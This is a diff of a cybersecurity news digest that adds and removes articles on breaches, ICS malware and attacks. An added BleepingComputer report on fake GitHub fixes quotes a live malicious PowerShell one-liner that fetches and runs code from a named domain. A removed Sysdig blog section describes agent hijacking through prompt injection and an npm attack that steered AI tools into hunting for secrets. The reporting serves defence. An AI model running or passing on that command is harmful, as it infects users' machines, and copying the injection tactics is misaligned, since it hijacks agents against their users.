@@ -1,15 +1,245 @@
-# CI Overwatch digest: 2026-12-19 19:50 PHT
-441 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
+# CI Overwatch digest: 2026-12-20 02:18 PHT
+428 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
 Evidence flags show where each record came from and how complete it is, not whether the claims are true. first-party = the vendor's or an official body's own feed; press = independent outlet; aggregator = a Google News search result; N sources = distinct feeds covering the story; text = full text saved, excerpt only, or no text saved.
 
-## Attacks, Breaches & Threat Intel (441)
-### [Never-before-seen cyberweapon used in US water system attacks](https://www.theregister.com/security/2026/12/19/never-before-seen-cyberweapon-used-in-us-water-system-attacks/5317848)
-2026-12-19 · The Register Security
+## Attacks, Breaches & Threat Intel (428)
+### [Oxnard Union confirms data breach two weeks after cyberattack](https://databreaches.net/2026/12/19/oxnard-union-confirms-data-breach-two-weeks-after-cyberattack/)
+2026-12-19 · Databreaches.net
+Evidence: press · single source · excerpt only
+
+> Here’s another recent breach where threat actors reached out directly to those affected when a district didn’t respond to their demands
+
+Here’s another recent breach where threat actors reached out directly to those affected when a district didn’t respond to their demands. Makena Huey reports: Oxnard Union High School District administration confirmed Dec. 18 that some student’s and staff member’s personal data was compromised in a cyberattack two weeks earlier. The confirmation came in a message...
+
+### [Fake fixes in OpenAI Codex, Claude Code GitHub Issues push malware](https://www.bleepingcomputer.com/news/security/fake-fixes-in-openai-codex-claude-code-github-issues-push-malware/)
+2026-12-19 · Bleeping Computer · Anthropic
 Evidence: press · single source · full text
 
-> The number of known malware strains designed to disrupt critical industrial systems hit double digits this year, with a newly discovered cyberweapon used in Iran-linked attacks...
+> Threat actors are replying to bug reports on GitHub with tailored fake fixes that trick users into running a PowerShell command that installs malware
 
-The number of known malware strains designed to disrupt critical industrial systems hit double digits this year, with a newly discovered cyberweapon used in Iran-linked attacks on US water systems. Operational technology (OT) security firm Dragos spotted the tenth known strain of industrial control system (ICS) malware and named it Turntag. “Turntag can be used against all controllers, anywhere, indiscriminately, as long as they don't have security controls enabled, and it can be reached from the internet, which the ones that they targeted were,” Dragos’ adversary hunter Jay Deen told The Register. Deen focuses on Middle Eastern threat groups targeting OT infrastructure worldwide and describes Turntag as a relatively “low-sophistication” piece of malware: just two Python scripts totaling 400 lines of code. “It could be written by hand, but they probably did use an LLM to help them build it,” he told us. But low sophistication doesn’t make it ineffective. The malware doesn’t require any vulnerability to exploit, nor does it need controller management credentials. It searches for industrial controllers reachable from the internet and abuses the same native industrial protocol functions that legitimate operators use. In July 2026, a new threat group that Dragos calls Struvite targeted more than 2,000 internet-exposed Rockwell Automation programmable logic controllers (PLCs) across multiple countries, including the US, in a campaign that involved its Turntag malware. “What we saw behind the scenes: up to 100 [water utilities] were impacted,” Deen said. “And then we started seeing reports coming not just in the US water utilities, but beyond that. So we were liaising with the UK government and some of the power infrastructure that [has been] hit.” ICS malware: Stuxnet to Turntag Malware expressly designed to target industrial control systems and operational technology is a rare breed – there have only been 10 of these malicious tools ever discovered, compared to well over 1 billion unique IT malware samples with hundreds of thousands of new variants discovered every single day. However, unlike their IT counterparts, which do things like encrypt data and steal login credentials, OT and ICS malware are cyberweapons that connect the digital and physical worlds. They can cause real-world physical damage and threaten essential services, or even human safety. Researchers largely consider Stuxnet, discovered in 2010, to be the first industrial cyberweapon. It was reportedly developed in a joint operation between the US and Israel to sabotage Iran's uranium-enrichment centrifuges. In 2024, researchers discovered two new ICS-specific malware variants dubbed Fuxnet and FrostyGoop. Both were used in the Russia-Ukraine war, shutting off heat to more than 600 apartment buildings in Ukraine in one instance, and jamming communications to gas, water, and sewage network sensors in Moscow in the other. Historically, ICS malware has been time consuming and difficult to build, requiring deep operational tech knowledge and even deeper pockets. “But at number 10 and even number nine with FrostyGoop, they took a lot less effort to operationalize and have an effect in a real life situation,” Deen said. “These malware are becoming more accessible, and they're lowering the barrier of sophistication to what adversaries can then enter into the ICS landscape.” Meet Struvite In a December report, Dragos identified the threat group behind the Turntag malware campaign as Struvite. According to the OT threat hunters, the group has been targeting internet-exposed PLCs since March. In April, the FBI, CISA, and other federal agencies warned that Iranian-affiliated groups had escalated their intrusions into critical US water and energy facilities, in some cases disrupting operations by targeting internet-exposed PLCs, including Rockwell Automation's Allen-Bradley devices. While Dragos does not attribute cyberattacks to specific individuals or nation-states, it does say that Struvite has “directly impacted the water, oil and natural gas, and electric sectors throughout 2026,” and the report notes that Struvite’s Turntag malware campaign targeting PLCs does coincide with intrusions at more than 100 water utilities across the US. Security researchers have blamed these water system attacks on Iran, and attributed the PLC compromises to CyberAv3ngers, a hacktivist crew linked to Iran's Islamic Revolutionary Guard Corps (IRGC). Dragos, however, says CyberAv3ngers overlaps with the group it tracks as Bauxite, while tracking Struvite separately based on their respective OT and ICS threat profiles. One week, two waves The July water attacks ran in two waves over one week, according to Dragos’ reporting. Between July 26 and 27, miscreants compromised internet-exposed Rockwell Automation MicroLogix 1100 and 1400 controllers, changing passwords and IP addresses, which caused operators to lose visibility and control over the devices. While Dragos wasn’t able to analyze the tooling used in this first wave, the OT threat hunters say it was likely based on EtherSploit/IP, a publicly available ICS security exploitation tool designed to interact with Rockwell Automation MicroLogix controllers. The attacks targeted water and wastewater systems in at least 12 states, according to public reporting cited by Dragos. Then, between July 28 and 31, a second wave of attacks by the same attackers, this time using Turntag, hit about 300 CompactLogix controllers. Around 97 percent of the targeted controllers had at least one value altered. “This activity did not attempt to lock operators out of the controllers. Instead, Turntag modified configured values on the targeted CompactLogix controllers, which would likely have continued to run with the new values in place,” the report says. “While the first wave removed operators' view and control, the second targeted the process's integrity.” In November, a hacktivist persona calling itself The American Reckoning released a set of artifacts it claimed were tied to the July 2026 water attacks. Dragos analyzed them, and assessed “with high confidence” that they were real and used in the July campaign targeting internet-exposed Rockwell Automation PLCs. It has since designated the scripts as ICS malware called Turntag. The threat group hasn’t disappeared. “The characteristics of the attack chain is: reconnaissance, enumeration, development, and attack,” Deen said, describing Struvite’s pattern. “We saw them doing reconnaissance earlier in the year, moving into enumeration, and then into attack in July. And we're starting to see them doing reconnaissance again as of late November. So at some point, we will likely see another attack attempt. I can't predict the future, but it's likely that they will operationalize again.” ®
+Threat actors are replying to bug reports on GitHub with tailored fake fixes that trick users into running a PowerShell command that installs malware.
+
+The comments have appeared on issues in OpenAI's Codex and Anthropic's Claude Code repositories, among several other projects.
+
+In at least one case, the developer who filed the bug report appears to have run the command.
+
+Replies written for each bug
+
+A researcher who asked not to be named told BleepingComputer they identified 50 malicious comments from 36 accounts across 45 repositories.
+
+BleepingComputer reviewed comments on Codex, Claude Code, Bambu Studio, and v2rayN, a proxy client with more than 123,000 stars on GitHub.
+
+All four point to the same domain. A fifth, on Audacity, was deleted by maintainers after a collaborator flagged it.
+
+Each reply is written for the issue it sits under. It claims to have hit the same bug, offers an invented root cause that reuses error strings and version numbers from the original report, and says the fix worked.
+
+The replies arrive fast, in some cases within minutes. On v2rayN, the bug report is in Chinese, while the fake fix is in English and correctly references details from the Chinese text and logs.
+
+The researcher says the personalization suggests the comments may be AI-generated, though this is unconfirmed.
+
+One command, one domain
+
+Each comment tells the user to open PowerShell and paste a one-line command.
+
+The command (shown below) assembles the domain syslog[.]sbs from fragments, so it never appears as plain text, then fetches and executes its contents in memory.
+
+Note: Readers should not copy-paste or run the command:
+
+iex (irm ("s{0}slog.s{1}" -f "y","bs"))
+
+The fragments are split differently from one comment to the next, likely to evade filters.
+
+At the time of writing, seven of the security vendors on VirusTotal flag the domain, while more than 50, including Google Safe Browsing, rate it clean.
+
+According to a ThreatFox entry, the domain only responds to requests with a PowerShell user agent. It serves a base64 and XOR-encoded loader that downloads a ZIP archive from a second server at 135.126.63[.]96.
+
+The archive contains runtime.exe, an executable posing as Microsoft's Sysinternals WinObj utility, which the loader launches.
+
+ThreatFox classifies it as an "Unknown Loader," and BleepingComputer has not yet determined the final payload.
+
+Issue author says the fix worked
+
+On the Claude Code issue, the developer who reported the bug replied to the fake fix.
+
+"I'm now seeing task lists after running this and restarting Claude. Why does this work?" they wrote.
+
+The malicious comment tells users to fully close and restart Claude Desktop after running the command, which may explain why the problem appeared to go away.
+
+The comments were hidden as "abuse", and the thread has since been locked.
+
+Responses elsewhere vary. Audacity's maintainers deleted the comment within about an hour of it being flagged.
+
+On Bambu Studio, the issue author warned others that "the response above is malware," but the comment itself remains visible, as do those on the Codex and v2rayN issues.
+
+Not limited to AI tools
+
+The targets are not limited to AI coding tools. Bambu Studio is a 3D printing slicer, Audacity an audio editor.
+
+A Reddit post describes bot accounts replying to issues on game recompilation projects with PowerShell commands disguised as GPU fixes. One commenter says they ran such a command "a couple weeks ago."
+
+The command was removed from the post, so BleepingComputer could not confirm whether it is part of the same campaign.
+
+GitHub has been abused this way before.
+
+In 2024, BleepingComputer reported on malware hosted through GitHub comments on Microsoft repositories, and on a fake "GitHub Scanner" campaign that used bogus issues to push the Lumma Stealer.
+
+The tactic is not unique to GitHub either. That year, cybercriminals also posed as helpful Stack Overflow users to push malware.
+
+Anyone who ran a command from one of these comments should treat the device as compromised and rotate credentials and tokens from a clean machine.
+
+BleepingComputer has reached out to GitHub, Anthropic, and OpenAI for comment.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+ChatGPT web and Codex are experiencing outages, OpenAI is rolling out a fix
+
+Anthropic’s Claude Fable 5.2 blocks fewer security tasks, while Mythos gets better at finding bugs
+
+Critical Linux kernel flaw allows remote root attacks on MPTCP servers
+
+GitHub says hackers breached 4,300 internal repos in May incident
+
+Learn to automate real work with this Claude course for $14.97
+
+### [Konami breach impacts up to 2.24 million accounts dating back to 2003](https://www.bleepingcomputer.com/news/security/konami-breach-impacts-up-to-224-million-accounts-dating-back-to-2003/)
+2026-12-19 · Bleeping Computer
+Evidence: press · single source · full text
+
+> Konami highlighted its immediate response after detecting the unauthorized access, blocking the attackers from its network, suspending the affected service, and initiating...
+
+Japanese gaming giant Konami disclosed that hackers accessed systems storing account data dating back to 200onat its online store, Konami Style.
+
+The company says that the incident impacts up to 2.24 million customer registration records and up to 6 million shipping transaction records.
+
+The hacker may have also obtained already sold digital game codes used for some Konami games and downloadable content.
+
+Konami is a major Japanese video game developer, publisher, and entertainment conglomerate, with an annual revenue of over $3 billion.
+
+They are known for video game titles such as Metal Gear Solid, eFootball (Pro Evolution Soccer), Silent Hill, Castlevania, and Bomberman, as well as the Yu-Gi-Oh! trading card game.
+
+Konami Style is the game company's official storefront in Japan, shipping to domestic addresses.
+
+According to Konami's announcement, customer data between July 24, 2003 and December 16, 2026, may have been leaked:
+
+Name
+
+Date of birth
+
+Telephone number
+
+Address
+
+Email address
+
+Purchase history (product ID, amount, date)
+
+Login ID (passwords not included)
+
+The exposed shipping information records, totaling 6 million, include only names, telephone numbers, and addresses.
+
+Passwords were not included in the potentially exposed registration data, and the company confirmed that no credit card information was leaked.
+
+Konami highlighted its immediate response after detecting the unauthorized access, blocking the attackers from its network, suspending the affected service, and initiating emergency maintenance.
+
+The gaming company also launched an investigation into the incident and has reported the event to Japan's Personal Information Protection Commission.
+
+Konami plans to inform affected customers individually by email. The current recommended action is to be cautious about unsolicited communications that may impersonate the firm or its services.
+
+“Please exercise caution and refrain from accessing any URLs provided, replying, or disclosing personal information,” Konami advised.
+
+The company did not disclose any details about the attacker, and no ransomware group has claimed the attack as of writing.
+
+Konami's disclosure follows two other major data breaches affecting Japanese gaming companies in recent months. In October, Capcom disclosed a breach of its CAPCOM ID service that exposed data associated with 11.7 million accounts.
+
+In November, SEGA confirmed that a breach at its third-party newsletter provider exposed the email addresses of 2.2 million subscribers.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+SEGA newsletter data breach exposes 2.2 million email addresses
+
+Capcom confirms data breach affecting 11.7 million accounts
+
+Luxury watchmaker OMEGA discloses data breach impacting customers
+
+Hostelworld data breach exposes guest bookings, contact details
+
+Nestlé confirms cyberattack impacting customer, partner data
+
+### [Never-before-seen cyberweapon used in US water system attacks](https://databreaches.net/2026/12/19/never-before-seen-cyberweapon-used-in-us-water-system-attacks/)
+2026-12-19 · Databreaches.net
+Evidence: press · 2 sources · excerpt only
+
+> Jessica Lyons reports: The number of known malware strains designed to disrupt critical industrial systems hit double digits this year, with a newly discovered cyberweapon used...
+
+Jessica Lyons reports: The number of known malware strains designed to disrupt critical industrial systems hit double digits this year, with a newly discovered cyberweapon used in Iran-linked attacks on US water systems. Operational technology (OT) security firm Dragos spotted the tenth known strain of industrial control system (ICS) malware and named it Turntag. “Turntag...
+
+### [Deloitte data breach exposed info of nearly 390,000 employees](https://databreaches.net/2026/12/19/deloitte-data-breach-exposed-info-of-nearly-390000-employees/)
+2026-12-19 · Databreaches.net · Deloitte
+Evidence: press · 2 sources · excerpt only
+
+> Sergiu Gatlan reports: Deloitte, one of the world’s largest accounting firms, revealed earlier this week that attackers stole the payroll data of nearly 390,000 employees in a...
+
+Sergiu Gatlan reports: Deloitte, one of the world’s largest accounting firms, revealed earlier this week that attackers stole the payroll data of nearly 390,000 employees in a September hack. The company sent breach notification letters to affected employees on Friday, saying that it detected the breach on September 21 and that the stolen data has...
+
+### [AI Attack Tools are Making Margin Calls on Tech Debt](https://databreaches.net/2026/12/19/ai-attack-tools-are-making-margin-calls-on-tech-debt/)
+2026-12-19 · Databreaches.net
+Evidence: press · 2 sources · excerpt only
+
+> Brian Krebs reports: The recent proliferation of easy to use AI-based cyberattack platforms has unleashed a torrent of data breaches and tech outages across corporate America...
+
+Brian Krebs reports: The recent proliferation of easy to use AI-based cyberattack platforms has unleashed a torrent of data breaches and tech outages across corporate America and the U.S. government in recent weeks. Security experts warn these attack platforms help to streamline and speed up intrusions, and that cybercriminals are finding rampant success with them...
+
+### [Russian Jailed in US for Role in ICS Hacking Spree](https://www.securityweek.com/russian-jailed-in-us-for-role-in-ics-hacking-spree/)
+2026-12-19 · SecurityWeek
+Evidence: press · single source · full text
+
+> A Russian national has been sentenced to eight years and four months in prison in the US for his role in cyberattacks against oil and gas infrastructure in the US and Europe,...
+
+A Russian national has been sentenced to eight years and four months in prison in the US for his role in cyberattacks against oil and gas infrastructure in the US and Europe, the US Department of Justice announced.
+
+The individual, Artem Vladimirovich Revenskii, 31, known to be using the online monikers ‘Digit’, ‘Digits’, and ‘.’, conspired with the Russian government-sponsored hacking group Sector16 to perform the intrusions.
+
+Revenskii was taken into custody in the Dominican Republic in November 2025. On May 14, 2026, he pleaded guilty to wire fraud conspiracy, computer damage conspiracy, and aggravated identity theft.
+
+According to his plea agreement and other court documents, Revenskii conspired with Sector16 from February 2025 to October 2025. Together, they hacked into ICS and SCADA systems at oil and gas critical entities in the US, France, Germany, Latvia, Ukraine, and other countries.
+
+Previously, Sector16 and pro-Russia hacktivist group Z-Pentest (also known as the Cyber Army of Russia_Reborn or CARR) boasted about hacking into a SCADA system at a Texas facility.
+
+In early 2025, Revenskii met Sector16’s leader. He agreed to help the group sell its services and also provided roughly $7,000 to $10,000 in funding to support the group’s hacking into SCADA systems in Ukraine.
+
+Advertisement. Scroll to continue reading.
+
+Revenskii and two co-conspirators worked on cyber operations targeting multiple entities in Ukraine, including a natural gas facility in Poltava, gas stations in Kyiv, and the Ukrainian electrical grid.
+
+He discussed the cyberattack on the Poltava facility with another co-conspirator, received a screenshot proving access to the internal SCADA systems, and prepared a proposal for Sector16 to share with customers such as the Russian government to secure additional funding.
+
+The Poltava facility was hacked in September 2025. In October 2025, the intruders made various system changes that resulted in the system detecting a critical error.
+
+Between March and October 2025, Sector16, working with Revenskii, hacked four to seven SCADA systems in the US, including systems at an oil and gas facility in North Dakota.
+
+A Sector16 co-conspirator gained access to what prosecutors described as the largest oil rig in the US, but access was lost while the group was negotiating with potential buyers.
+
+In addition to the ICS/SCADA hacking operations, Revenskii also engaged in hotel room reservation fraud. He and his co-conspirators (members of the 22C hacking group and complicit hotel employees) used stolen travel-site credentials to make reservations using stolen funds.
+
+As part of the scheme, he created fake travel websites to trick victims into installing malware that provided him with remote access to their systems. He used the access to collect personal information, including financial information.
+
+Revenskii and his co-conspirators intended to make at least $150,000 through the fraudulent hotel-booking scheme, which ran from October 2024 to October 2025.
 
 ### [The RAT is out of the bag. (Research Saturday)](https://thecyberwire.com/podcasts/research-saturday/454/notes)
 2026-12-19 · CyberWire Daily
@@ -2305,14 +2535,6 @@ Additionally, the company explains that tag and deployment protections were impl
 
 To address these issues, 1Password now requires the full and mandated security tooling stack to run on Linux devices that can access sensitive resources. The company has updated its internal GitHub Enterprise Managed Users (EMU) organization and now restricts the creation, modification, or deletion of tags under the release/ prefix to approved release automation.
 
-### [1Password to ditch corporate Linux devices after bogus job interview led to breach](https://www.theregister.com/security/2026/12/18/1password-to-ditch-corporate-linux-devices-after-bogus-job-interview-led-to-breach/5317662)
-2026-12-18 · The Register Security · 1Password
-Evidence: press · single source · full text
-
-> The company's investigation indicates that the attacker used an existing SSH connection to move from the compromised personal computer to the developer's corporate Linux...
-
-1Password is retiring Linux computers from its internal device fleet after a developer's encounter with a bogus recruiter led to the theft of customer data and the password manager's private source code. The Canadian security biz, which disclosed the breach last month, published its root cause analysis and a technical breakdown of the intrusion on Thursday, revealing a series of security shortcomings that allowed the intruder to get as far as its production environment. The trouble began when a 1Password developer was approached on LinkedIn by a bogus recruiter purporting to be hiring for a backend engineering role at a major European fintech firm. On November 14, the developer ran a malicious coding exercise supplied by the recruiter on their personal computer. The company's investigation indicates that the attacker used an existing SSH connection to move from the compromised personal computer to the developer's corporate Linux machine, which lacked the full suite of mandatory security tools. Having pinched the developer's GitHub authentication token, the intruder began downloading private source code repositories on November 17. Two days later, they got their own code running in production. While 1Password required code changes to be reviewed before they could be merged, its release process allowed code to be tagged for deployment without going through those same checks. The attacker was also able to get their hands on repository-level secrets through workflows running on unreviewed branches. The malicious code was live for 24 minutes before 1Password rolled back the affected backend service. That was enough time for the intruder to make off with customer names, email addresses, account metadata, and tokens used in some account recovery and invitation emails. 1Password still hasn't put a figure on the number of customers affected, although it confirmed the stolen records came exclusively from its US environment. Its European and Canadian environments run on separate infrastructure. The company says its investigation found no evidence that encrypted password vaults were accessed or downloaded and that none of the stolen data, including the recovery tokens, is sufficient on its own to access customer accounts. Recovery and provisioning also require a separate confirmation code sent by email, 1Password says. It has increased those codes from six numeric digits to ten alphanumeric characters. Until its corporate Linux machines are retired, 1Password says they must run the full mandatory security tooling stack to access sensitive company resources. Inbound remote connections to corporate devices, previously prohibited by company policy, are now technically blocked. 1Password has also tightened its release controls and restricted access to publishing credentials. The use of bogus job interviews to compromise developers' machines is a well-worn tactic among North Korean hackers, notably those behind the Contagious Interview campaign, although 1Password has not publicly attributed the intrusion. The password manager says its own investigation is complete, but has enlisted CrowdStrike to independently verify its findings and the effectiveness of its remediation efforts. That work is ongoing. ®
-
 ### [US State Department takes some systems offline following ‘potential security incident,’ internal memo shows](https://databreaches.net/2026/12/18/us-state-department-takes-some-systems-offline-following-potential-security-incident-internal-memo-shows/)
 2026-12-18 · Databreaches.net
 Evidence: press · single source · excerpt only
@@ -2953,7 +3175,7 @@ Available at a fixed subscription with no token costs or per-call charges, Fiora
 
 ### [Deloitte data breach exposed info of nearly 390,000 employees](https://www.bleepingcomputer.com/news/security/deloitte-breach-exposed-payroll-data-of-nearly-390-000-employees/)
 2026-12-18 · Bleeping Computer · Deloitte
-Evidence: press · single source · full text
+Evidence: press · 2 sources · full text
 
 > Deloitte, one of the world's largest accounting firms, revealed earlier this week that attackers stole the payroll data of nearly 390,000 employees in a September hack
 
@@ -2999,7 +3221,7 @@ Energy giant ENGIE discloses data breach affecting customers
 
 ### [Deloitte data breach exposed info of nearly 390,000 employees](https://news.google.com/rss/articles/CBMisgFBVV95cUxQX2JnWFdnZ2c4TVRzOHZtbzVHZHpHYk9zM2pDUU5CS3FhUzZVbUZSMWZ6eGhzNG1sWE1DZ2xzUmMtZmU3bUN3WmtKUXVYMzdMZUdiNXp4ZVozX05LeUxSb3JvYkU1cHcxdXp0QVdKVDJlZkpVNW92SXh2eEpROW9KVWVGUmhPazJqVVB0TmdkODhoYjVxWVFPZ0xCc3RDUHpoRDNtMVRHSFA5M1BkRUNqbmZn0gG3AUFVX3lxTE1lRlhadGpyUElocHRheTVrUzhoTjhRMm1MNExRV0R3RVZ3eFV3TnJxLUhBTXI1UG8xRW41TGN2N24ycEprUGd0QXgzMlVGdG5XUUN3NEk3WDdaUXdBYU1tZmc5UWVNUTJKbXFzVGdweTVoUGxZN3YwS1QzZnNKT2tLdXJnVmJNS1kxd2RSMm85aEJoZjN1VmVOV0JRZjYxVlByWllDLWlWdWRHVlpWLWxyR2IySjgwVQ?oc=5)
 2026-12-18 · Google News: Deloitte · Deloitte
-Evidence: aggregator · single source · no text
+Evidence: aggregator · 2 sources · no text
 
 ### [Cloaked phishing kit built for live vishing calls targets customers of some 40 banks](https://www.helpnetsecurity.com/2026/12/18/vishing-phishing-kit-us-uk-banks/)
 2026-12-18 · Help Net Security
@@ -3118,14 +3340,6 @@ The second notification this year
 He believes that after several incidents involving personal information, company leadership should review how sensitive customer data is collected, stored and shared within the business and with third-party providers.
 
 “Does the provider need to keep a copy of someone’s passport and selfie, or can it simply retain a record confirming that the person’s identity was verified? Keeping sensitive information beyond what is necessary creates additional risk if the provider is later breached,” Centrella concluded.
-
-### [Blue Badge holders' personal details exposed in parking supplier breach](https://www.theregister.com/security/2026/12/18/blue-badge-holders-personal-details-exposed-in-parking-supplier-breach/5317266)
-2026-12-18 · The Register Security
-Evidence: press · single source · full text
-
-> Parking operator APCOA UK has warned Blue Badge holders that their personal information and parking records were exposed in a cyberattack on a technology supplier
-
-Parking operator APCOA UK has warned Blue Badge holders that their personal information and parking records were exposed in a cyberattack on a technology supplier. Blue Badges provide parking concessions for eligible disabled people traveling as drivers or passengers. The concessions vary by location, and private car parks set their own rules. The firm, which manages sites including airports, railway stations, and hospitals, notified impacted customers this week following a suspected attack on Mobile Worker Plus Limited. Compromised data includes names, titles, email and home addresses, telephone numbers, usernames, user roles, account statuses and creation dates, vehicle registration numbers, Blue Badge permit details, and transaction histories. APCOA said banking, payment, and password data were not exposed. The attack specifically affected data held in APCOA's Blue Badge portal, the email notification stated. At participating APCOA car parks using automatic number plate recognition (ANPR), Blue Badge holders must register their vehicles through the operator's portal to receive free parking. "We took immediate action to secure the affected systems and are working with cyber security specialists," APCOA's email notification said. "We would like to reassure you that APCOA takes the security of customer information extremely seriously and we are taking appropriate actions to manage the incident. "We would advise you to remain alert to unexpected emails, calls or text messages requesting personal or financial information, particularly those referring to your Blue Badge. "We apologise for any inconvenience or concern this may cause." Mobile Worker Plus supplies parking operators with technology including ticket-issuing systems, workforce management software, and consumer apps. In a statement, APCOA echoed the facts of its customer notification email, adding that it had reported the incident to the Information Commission's Office. APCOA describes itself as "Europe's leading parking operator," managing 1.8 million parking spaces across more than 13,000 locations in 11 countries. Mobile Worker Plus did not immediately respond to our request for comment. ®
 
 ### [1Password links November security breach to fake job interview](https://www.bleepingcomputer.com/news/security/1password-links-november-security-breach-to-fake-job-interview/)
 2026-12-18 · Bleeping Computer · 1Password
@@ -3711,14 +3925,6 @@ ebb9f634ae7fec9b4627b7d33479ea802454e661
 
 6f01cd49c559ff36f86ddb79d1833f591f81c9ea
 
-### [Three critical VMware vulns allow attackers to execute code on the host](https://www.theregister.com/virtualization/2026/12/18/three-critical-vmware-vulns-allow-attackers-to-execute-code-on-the-host/5317592)
-2026-12-18 · The Register Security
-Evidence: press · 2 sources · full text
-
-> VMware on Thursday revealed its key products contain critical vulnerabilities that can allow an attacker to execute code on the host
-
-VMware on Thursday revealed its key products contain critical vulnerabilities that can allow an attacker to execute code on the host. CVE-2026-149556 is a 9.3-rated SVGA out-of-bounds memory access vulnerability in the company’s flagship ESX hypervisor and Cloud Foundation suite, plus the Workstation and Fusion desktop hypervisors. It’s the worst of the lot because it’s a VM escape – the worst case scenario in which an attacker with access to a guest VM can execute code on a host. The culprit is a virtual SVGA device, and the flaw is only present in VMs that have 3D graphics enabled. If exploited, a malicious actor with local administrative privileges on a virtual machine could execute code on the host. VMware has updated its software to address the issues. If it’s not possible to install that new code – VMware acknowledges that the pre-holiday timing of its advisory is “not optimal” – users can disable 3D graphics in a VM. VMware warns that doing so “requires a guest operating system reboot for every virtual machine that has 3D graphics enabled.” CVE-2026-149557 only effects Workstation and Fusion. It’s also a 9.3-rated a heap-overflow vulnerability that can facilitate to executing code on the host. The vulnerability is in the Plan 9 Filesystem Protocol, which enables communication between guest and host and is disabled by default. CVE-2026-149558 also earned a 9.3 rating and only impacts Workstation and Fusion. It’s an easier one to handle as it is only present in the VMXNET3 virtual network adapter. No other vNIC has the problem. Also on Thursday, VMware addressed CVE-2026-126533, a 9.9-rated Kubernetes flaw present in its vSphere Supervisor, Data Services Manager, vSphere Kubernetes, Cloud Foundation, vSphere Foundation and VMware Telco Cloud Platform products. The flaw is present in Kubernetes' kube-controller-manager and k8s.io/client-go tools, which expose the garbage collector's privileged service account and grant cluster-wide access across every namespace of an affected cluster and of any Kubernetes clusters it manages. VMware’s products aren’t immune to that, so the Broadcom business unit has recommended mitigation strategies that we can’t see as Virtzilla’s knowledge base articles are only accessible to those with appropriate product licenses. The Kubernetes project advises upgrading to patched versions of kube-controller-manager and k8s.io/client-go v0.37.4. At a guess, VMware offers the same advice, with some details on how to do the upgrade for its products. ®
-
 ### [1Password Hack Began With a Fake Job Interview and Led to Customer Account Data Theft](https://thehackernews.com/2026/12/1password-hack-began-with-fake-job.html)
 2026-12-18 · The Hacker News · 1Password
 Evidence: press · 3 sources · full text
@@ -3887,80 +4093,6 @@ References SANS Institute - FOR578: Cyber Threat Intelligence Curriculum & GIAC 
 
 (c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License.
 
-### [Why your coding agent looks like a C2 implant](https://www.sysdig.com/blog/why-your-coding-agent-looks-like-a-c2-implant)
-2026-12-18 · Falco / Sysdig Blog · Falco / Sysdig
-Evidence: first-party · single source · full text
-
-> In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections
-
-I recently joined a panel on AI agent security with the VP and Head of AI Security at Sapiens, Matt Adams, at the Ground Truth London event. The discussion helped sharpen my own mental model of AI agentic security, and to see firsthand how much variation there is amongst organizations and their approach to AI security. In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections.
-
-My take is that we must treat a coding agent as an untrusted actor using a trusted identity, and anchor the controls and records we rely on outside its loop. Starting from what a coding agent really does, look at how it fails, and where the controls and records can sit so that they still hold up when the agent gets it wrong.
-
-What a coding agent really does
-
-Strip away the AI branding and look at what we install when we adopt an agentic harness: a local process with access to the shell, the filesystem, and the user's credentials. This harness packages local context, sends it over HTTPS to a remote endpoint, gets structured instructions back, runs them, and feeds the output into the next turn.
-
-If you are familiar with offensive tooling, this looks similar to a C2 implant. A command-and-control (C2) implant runs on a host, beacons out over normal web traffic, runs commands through local modules, and sends back the output. A coding agent runs the same loop, with its control plane behind the model provider's API.
-
-The obvious difference is who sits at the other end and how the program ends up on your machine. For an agent, the other end is, hopefully, a legitimate model provider, but the key point here is that whoever can assign the agent tasks inherits its reach: the shell, the files, and the credentials of the user who runs it. This analogy has limits; an agent is not malware, and it usually does what we ask. But I think it is useful to highlight the risks we accept when we install agents.
-
-Unsurprisingly, attackers have started to experiment with the victim's own agents. In the s1ngularity supply chain attack of August 2025, a malicious Nx package on npm prompted the AI command-line tools already on the victims' machines to search the filesystem for secrets and configuration files. The technique was crude, but it shows attackers are experimenting with using the agents that we already run.
-
-Mistake or hijacking?
-
-If whoever tasks the agent inherits its reach, the next question is how the agent ends up doing something we did not want. For agents, the risks come down to two broad cases:
-
-Misinterpretation is easy to picture. Ask a colleague to "clean up the test environment," and shared context sets the limits without anyone saying them. Ask an agent, and it fills the gaps with its best statistical guess. Better models and more context will make that gap smaller, but I do not think they will close it. Natural language is ambiguous, and that ambiguity is both what makes agents useful and where much of the new risk comes from. If we had to state every constraint formally, we would lose the convenience that made us adopt agents in the first place.
-
-Hijacking comes from a missing separation between instructions and data. Models read trusted instructions and untrusted content in the same token stream, so code comments, issues, READMEs, web pages, and MCP tool descriptions can all steer what the agent does. In the C2 frame, this is indirect remote command execution over a trusted channel. When OpenAI described its defenses for ChatGPT Atlas in late 2025, it said that prompt injection "is unlikely to ever be fully 'solved.'"
-
-Both failures come from basic properties of the models, so we should expect them to be a possibility with any model that we can use today. You cannot filter every injected instruction or rule out every misreading, so the useful question is where to put the controls that still hold when the agent gets it wrong.
-
-A layered view of the agentic deployment
-
-If a failure cannot be removed inside the agent, the answer has to come from the architecture around it. The controls we lean on should be the ones that do not depend on the model being right.
-
-Architectural patterns such as Simon Willison's lethal trifecta and Meta's Agents Rule of Two, or running the agent in a contained environment, are the best way to limit what a failure can cost before it happens. But the safest agent is often the least useful one, so we tend to accept some degree of risk on purpose. Whatever architecture we choose, we still need layers that govern what the agent does and detect when an accepted risk turns into an incident.
-
-When building a detection and control strategy, I find it useful to look at where each component of the agentic loop runs. The picture above shows two boundaries: what we control, and what depends on the model being right.
-
